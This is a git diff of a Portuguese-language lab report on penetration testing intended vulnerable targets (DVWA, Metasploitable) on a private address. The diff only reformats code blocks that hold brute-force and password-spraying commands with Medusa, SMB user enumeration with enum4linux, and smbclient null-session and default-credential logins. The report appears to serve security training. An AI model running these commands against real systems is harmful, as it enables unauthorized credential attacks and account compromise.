@@ -101,7 +101,7 @@ Cenário 3: Autenticação em Formulário Web (DVWA - Damn Vulnerable Web Applic
 
 - Comando Utilizado:
 ```
-	medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M http \ -m PAGE:'/dvwa/login.php' \ -m FORM:'username="USER"&password="PASS"&Login=Login' \ -m 'FAIL=Login failed' -t 4 | tee docs/resultados/force_brute_http_Medusa-output.txt
+medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M http \ -m PAGE:'/dvwa/login.php' \ -m FORM:'username="USER"&password="PASS"&Login=Login' \ -m 'FAIL=Login failed' -t 4 | tee docs/resultados/force_brute_http_Medusa-output.txt
 ```
 
 - Análise de Risco: Na abordagem a cima, o Medusa se mostrou ineficaz pois resultou em falsos positivos
@@ -129,24 +129,27 @@ Cenário 4: Ataque em Cadeia — Enumeração SMB e Password Spraying
 
 	- Enumeração via enum4linux:
 ```
-	all:
-	enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
+all:
+enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
 		
-	userlist:
-	enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
+userlist:
+enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
 ```
 	
 	- Password Spraying via Medusa:
+
 ```
 	medusa -h 192.168.56.102 -U wordlists/usuarios_alvo.txt -P wordlists/senhas_fracas.txt -M smbnt -t 2 | tee docs/resultados/spray_output.txt
 ```
 	
 	- Testando acesso anonimo(nulidade) via smbclient:
+
 ```
 	smbclient -L "//192.168.56.102" -N | tee docs/resultados/smb_null.txt
 ```
 
 	- Testando acesso autenticado via smbclient:
+
 ```
 	echo "msfadmin" | smbclient -L "//192.168.56.102" -U "msfadmin" | tee docs/resultados/smb_msfadmin.txt
 ```
